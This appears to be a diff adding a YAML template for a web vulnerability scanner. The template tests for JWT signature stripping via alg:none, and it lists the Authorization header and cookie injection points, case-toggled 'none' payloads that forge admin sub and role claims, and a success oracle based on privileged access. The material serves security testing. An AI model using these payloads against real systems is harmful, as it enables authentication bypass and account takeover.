@@ -1,0 +1,47 @@
+id: jwt-alg-none-bypass
+vuln_class: jwt
+title: JWT signature stripping via alg:none
+tech_signature:
+  surface:
+  - token
+  - jwt
+  - authorization
+  - bearer
+  - session
+  - auth
+  - access_token
+  - id_token
+  backend:
+  - jwt
+  - jose
+  - node
+  - java
+  - python
+  - oauth
+injection_points:
+- in: header
+  field: Authorization
+- in: cookie
+  field: jwt|token|session|access_token
+payloads:
+- '{"alg":"none","typ":"JWT"} with modified claims and an empty signature segment'
+- '{"alg":"None"} payload {"sub":"admin","role":"admin"} .'
+- '{"alg":"nOnE"} payload with elevated role and trailing dot, no signature'
+mutations:
+- case-toggle
+oracle:
+  type: auth-state-change
+  signal: a token whose signature was removed under alg:none (with tampered sub/role
+    claims) is accepted and grants the elevated/other-user session, where a correctly-signed
+    baseline is required
+  detect:
+    status_in:
+    - 200
+    privileged_access_granted: true
+severity: critical
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: JSON Web Token/README.md
